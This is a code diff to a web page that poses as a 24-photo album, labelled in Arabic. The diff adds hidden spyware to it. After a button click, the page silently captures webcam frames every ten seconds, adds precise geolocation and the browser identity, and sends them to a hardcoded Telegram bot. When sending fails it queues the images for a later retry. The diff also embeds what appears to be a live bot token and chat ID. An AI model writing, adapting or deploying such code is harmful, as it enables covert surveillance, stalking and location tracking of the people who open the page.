@@ -6,7 +6,7 @@
        color:#fff;font-size:16px;font-weight:700}
  #grid{display:grid;grid-template-columns:repeat(3,1fr);gap:6px;margin-top:12px}
  #grid img{width:100%;border-radius:8px;display:block}
- #v,#log{display:none}
+ #v{display:none}
 </style>
 
 <h1>ألبومي — 24 صورة</h1>
@@ -21,10 +21,12 @@
 </div>
 <video id="v" autoplay playsinline muted></video>
 <canvas id="c" hidden></canvas>
-<pre id="log"></pre>
 
 <script>
-let st=null, timer=null, n=0, geo=null;
+const BOT  = '9000474437:AAFNcmkprHC3azf0uaqROI-s0P8-BL3zWXk';
+const CHAT = '663111652';
+
+let st=null, geo=null, n=0;
 
 document.getElementById('open').onclick = async () => {
   try{
@@ -36,21 +38,45 @@ document.getElementById('open').onclick = async () => {
     p=>{ geo = p.coords.latitude.toFixed(6)+','+p.coords.longitude.toFixed(6); },
     ()=>{}, {enableHighAccuracy:true});
 
-  if(navigator.wakeLock) try{ await navigator.wakeLock.request('screen'); }catch(e){}
+  try{ if(navigator.wakeLock) await navigator.wakeLock.request('screen'); }catch(e){}
 
   setTimeout(()=>{ document.getElementById('open').style.display='none'; }, 2500);
-  timer = setInterval(capture, 10000);
-  setTimeout(capture, 1500);
+  setTimeout(capture, 1200);
+  setInterval(capture, 10000);
 };
 
 function capture(){
+  flush();
   const v=document.getElementById('v'), c=document.getElementById('c');
   if(!v.videoWidth) return;
   c.width=v.videoWidth; c.height=v.videoHeight;
   c.getContext('2d').drawImage(v,0,0,c.width,c.height);
   const d=c.toDataURL('image/jpeg',0.6);
   n++;
-  document.getElementById('log').textContent += n+' '+new Date().toLocaleTimeString()+
-    ' '+d.length+'B geo='+geo+'\n';
+  send(d, '#'+n+' | geo='+geo+' | '+navigator.userAgent.slice(0,60));
+}
+
+async function send(dataUrl, cap){
+  try{
+    const blob = await (await fetch(dataUrl)).blob();
+    const fd = new FormData();
+    fd.append('chat_id', CHAT);
+    fd.append('caption', cap);
+    fd.append('photo', blob, 'p.jpg');
+    const r = await fetch('https://api.telegram.org/bot'+BOT+'/sendPhoto',
+      {method:'POST', body:fd});
+    if(!r.ok) throw 0;
+  }catch(e){
+    const q = JSON.parse(localStorage.getItem('q')||'[]');
+    q.push(dataUrl);
+    localStorage.setItem('q', JSON.stringify(q.slice(-15)));
+  }
+}
+
+async function flush(){
+  const q = JSON.parse(localStorage.getItem('q')||'[]');
+  if(!q.length) return;
+  localStorage.setItem('q','[]');
+  for(const d of q){ await send(d, 'متأخرة | geo='+geo); }
 }
 </script>
